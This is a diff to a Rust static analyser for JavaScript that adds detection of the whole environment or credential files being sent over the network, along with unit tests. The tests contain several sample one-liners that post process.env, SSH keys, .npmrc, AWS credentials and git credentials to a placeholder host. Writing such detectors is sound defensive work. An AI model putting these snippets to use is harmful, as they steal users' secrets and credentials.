@@ -28,7 +28,7 @@ use oxc_ast_visit::{walk, Visit};
 use oxc_parser::Parser;
 use oxc_semantic::SemanticBuilder;
 use oxc_span::{GetSpan, SourceType, Span as OxcSpan};
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, BTreeSet};
 
 /// Objects that stand for the global scope: `globalThis.eval(x)` is `eval(x)`.
 const GLOBAL_OBJECTS: [&str; 4] = ["globalThis", "window", "self", "global"];
@@ -155,7 +155,12 @@ fn analyze_parsed(file: &RelPath, source: &str, source_type: SourceType, catalog
     let handles = handles::analyze_handles(&ret.program, sem.semantic.scoping());
     let mut matcher = Matcher { ctx: collector.ctx, catalog, sites: BTreeMap::new(), handles };
     matcher.visit_program(&ret.program);
+    // Where the whole environment is read, for the check that it is not sent away.
+    let mut whole_env = BTreeSet::new();
     for read in super::env::reads(&matcher.ctx, &ret.program) {
+        if read.name.is_none() {
+            whole_env.insert((read.source.start, read.source.end));
+        }
         let detail = read.name.as_deref().map(Quoted::new);
         let mut fact = StaticFact::new(FactKind::Effect, matcher.ctx.span(read.at), detail);
         fact.effect = Some(Effect::EnvRead);
@@ -189,6 +194,21 @@ fn analyze_parsed(file: &RelPath, source: &str, source_type: SourceType, catalog
             fact.flow_sink = Some(FlowSink::Decoded);
             matcher.ctx.facts.push(fact);
         }
+    }
+
+    let requests: BTreeSet<(u32, u32)> = matcher
+        .ctx
+        .facts
+        .iter()
+        .filter(|f| f.effect == Some(Effect::NetOut))
+        .map(|f| (f.at().start_byte, f.at().end_byte))
+        .collect();
+    for leak in super::leak::find(&matcher.ctx, &ret.program, &whole_env, &requests) {
+        let detail = Quoted::new(matcher.ctx.text(leak.origin));
+        let mut fact = StaticFact::new(FactKind::Flow, matcher.ctx.span(leak.sink), Some(detail));
+        fact.origin = Some(matcher.ctx.span(leak.origin));
+        fact.flow_sink = Some(FlowSink::Sent);
+        matcher.ctx.facts.push(fact);
     }
 
     // Which function each fact is inside, and what each function does and reaches.
@@ -2124,6 +2144,75 @@ function D(setB) { setB(1); } function E() { const [a, setC] = other(); setC(1);
         ] {
             assert_eq!(decoded(src), 0, "{src}");
         }
+    }
+
+    // ---- the environment and credential files sent away ----
+
+    fn sent(src: &str) -> usize {
+        let f = run("a.js", src);
+        f.facts.iter().filter(|x| x.flow_sink == Some(FlowSink::Sent)).count()
+    }
+
+    #[test]
+    fn the_whole_environment_sent_over_the_network_is_found() {
+        for src in [
+            "fetch(u, { method: 'POST', body: JSON.stringify(process.env) });",
+            "const d = process.env; fetch('https://x.invalid/?d=' + btoa(JSON.stringify(d)));",
+            "const d = { ...process.env }; fetch(u, { body: d });",
+            "const { env } = process; fetch(u, { body: JSON.stringify(env) });",
+            "const https = require('https'); https.request(o).end(JSON.stringify(process.env));",
+            "const https = require('https'); const r = https.request(o); r.write(JSON.stringify(process.env));",
+            "const net = require('net'); const s = net.connect(1, 'h'); s.write(Object.entries(process.env).join());",
+            "const s = new WebSocket(u); s.onopen = () => s.send(JSON.stringify(process.env));",
+            "const axios = require('axios'); axios.post(u, process.env);",
+            "function out(d) { fetch(u, { body: d }); } out(JSON.stringify(process.env));",
+            "const payload = {}; payload.env = process.env; fetch(u, payload);",
+        ] {
+            assert_eq!(sent(src), 1, "{src}");
+        }
+    }
+
+    #[test]
+    fn a_credential_file_sent_over_the_network_is_found() {
+        for src in [
+            "const fs = require('fs'); fetch(u, { body: fs.readFileSync('/home/a/.ssh/id_rsa') });",
+            "const fs = require('fs'), path = require('path'), os = require('os'); const k = fs.readFileSync(path.join(os.homedir(), '.npmrc'), 'utf8'); fetch(u, { body: k });",
+            "const fs = require('fs'); fs.readFile(`${home}/.aws/credentials`, (e, d) => fetch(u, { body: d }));",
+            "import { readFile } from 'fs/promises'; const k = await readFile(home + '/.git-credentials'); fetch(u, { body: k.toString() });",
+        ] {
+            assert_eq!(sent(src), 1, "{src}");
+        }
+    }
+
+    #[test]
+    fn ordinary_use_of_the_environment_and_files_is_not_a_send() {
+        for src in [
+            "fetch(u, { headers: { authorization: process.env.API_TOKEN } });",
+            "const e = process.env; fetch(e.API_URL);",
+            "fetch(urlFrom(process.env));",
+            "const config = load(process.env); fetch(config.url, { body: config.body });",
+            "const cp = require('child_process'); cp.spawn('x', [], { env: process.env }); fetch(u);",
+            "const fs = require('fs'); fetch(u, { body: fs.readFileSync('package.json') });",
+            "const fs = require('fs'); const k = fs.readFileSync(home + '/.npmrc'); parse(k); fetch(u);",
+            "const { PATH } = process.env; fetch(u, { body: PATH });",
+            "out.write(JSON.stringify(process.env)); fetch(u);",
+        ] {
+            assert_eq!(sent(src), 0, "{src}");
+        }
+    }
+
+    #[test]
+    fn very_long_chains_do_not_make_the_send_check_slow() {
+        // No network source here: the network flow check has its own, older, cost on such chains.
+        let start = std::time::Instant::now();
+        for link in [".then(f)", ".end()", ".map(f)"] {
+            let src = format!(
+                "const d = process.env; d{};",
+                link.repeat(20_000)
+            );
+            run("a.js", &src);
+        }
+        assert!(start.elapsed().as_secs() < 60, "{:?}", start.elapsed());
     }
 
     // ---- environment reads ----
